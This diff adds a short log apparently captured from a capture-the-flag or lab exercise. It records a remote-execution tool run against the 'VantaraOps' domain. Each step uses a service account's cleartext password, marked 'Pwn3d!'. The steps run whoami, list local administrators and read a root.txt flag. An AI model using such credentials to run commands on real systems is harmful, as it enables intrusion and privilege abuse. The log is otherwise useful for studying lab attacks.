@@ -1,0 +1,24 @@
+== whoami ==
+) (domain:VantaraOps) 
+[+] VantaraOps\svc_vdi_mgmt:56tyghbn%^TYGHBN (Pwn3d!)
+[+] Executed command (shell type: cmd)
+vantaraops\svc_vdi_mgmt
+== local admins ==
+) (domain:VantaraOps) 
+[+] VantaraOps\svc_vdi_mgmt:56tyghbn%^TYGHBN (Pwn3d!)
+[+] Executed command (shell type: cmd)
+Alias name     administrators
+Comment        Administrators have complete and unrestricted access to the computer/domain
+
+Members
+
+-------------------------------------------------------------------------------
+Administrator
+svc_vdi_mgmt
+The command completed successfully.
+
+== root.txt ==
+) (domain:VantaraOps) 
+[+] VantaraOps\svc_vdi_mgmt:56tyghbn%^TYGHBN (Pwn3d!)
+[+] Executed command (shell type: cmd)
+1ts_N0t_a_BuG_1ts_a_F3atur3
